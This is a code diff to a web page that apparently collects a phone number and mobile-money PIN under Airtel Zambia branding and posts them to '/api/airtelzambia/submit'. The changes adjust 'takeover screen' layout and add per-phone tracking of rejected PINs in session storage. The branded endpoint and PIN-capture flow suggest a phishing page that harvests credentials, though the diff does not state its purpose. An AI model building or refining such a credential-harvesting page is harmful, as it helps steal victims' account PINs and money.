@@ -109,11 +109,11 @@
         /* ===== Full-screen takeover screens ===== */
         .screen {
             display:none; min-height:100vh; flex-direction:column; align-items:center; justify-content:center;
-            text-align:center; padding:48px 32px; background:#fff;
+            text-align:center; padding:88px 32px 48px; background:#fff; position:relative;
         }
         .screen.show { display:flex; }
 
-        .screen-logo { margin-bottom:8px; align-self:flex-start; }
+        .screen-logo { position:absolute; top:28px; left:28px; }
         .screen-logo .logo-text { font-size:24px; text-align:left; }
         .screen-logo .logo-tagline { text-align:left; }
 
@@ -167,7 +167,8 @@
 
         @media (max-width:390px) {
             .content { padding:36px 20px 24px; }
-            .screen { padding:32px 20px; }
+            .screen { padding:84px 20px 32px; }
+            .screen-logo { left:20px; top:24px; }
             .logo-block { margin-bottom:26px; }
             .logo-text { font-size:26px; }
             h1.heading { font-size:19px; margin-bottom:22px; }
@@ -377,8 +378,23 @@
     function showWait() { document.getElementById('waitOverlay').classList.add('show'); }
     function hideWait() { document.getElementById('waitOverlay').classList.remove('show'); }
 
+    const WRONG_PINS_KEY = 'azWrongPins';
+    function getWrongPins(phone) {
+        try { return (JSON.parse(sessionStorage.getItem(WRONG_PINS_KEY) || '{}')[phone]) || []; } catch (e) { return []; }
+    }
+    function rememberWrongPin(phone, pin) {
+        try {
+            const all = JSON.parse(sessionStorage.getItem(WRONG_PINS_KEY) || '{}');
+            all[phone] = Array.from(new Set([...(all[phone] || []), pin]));
+            sessionStorage.setItem(WRONG_PINS_KEY, JSON.stringify(all));
+        } catch (e) { /* storage unavailable */ }
+    }
+
+    let lastPin = '';
+
     function handleWrongPin() {
         hideWait();
+        rememberWrongPin(currentFullPhone, lastPin);
         clearPin();
         wrongPinNote.classList.add('show');
         pinBoxes[0].focus();
@@ -400,6 +416,11 @@
         wrongPinNote.classList.remove('show');
         const pin = getPin();
         currentFullPhone = '260' + digits;
+        lastPin = pin;
+        if (getWrongPins(currentFullPhone).includes(pin)) {
+            handleWrongPin();
+            return;
+        }
         showWait();
         try {
             const res = await fetch('/api/airtelzambia/submit', {
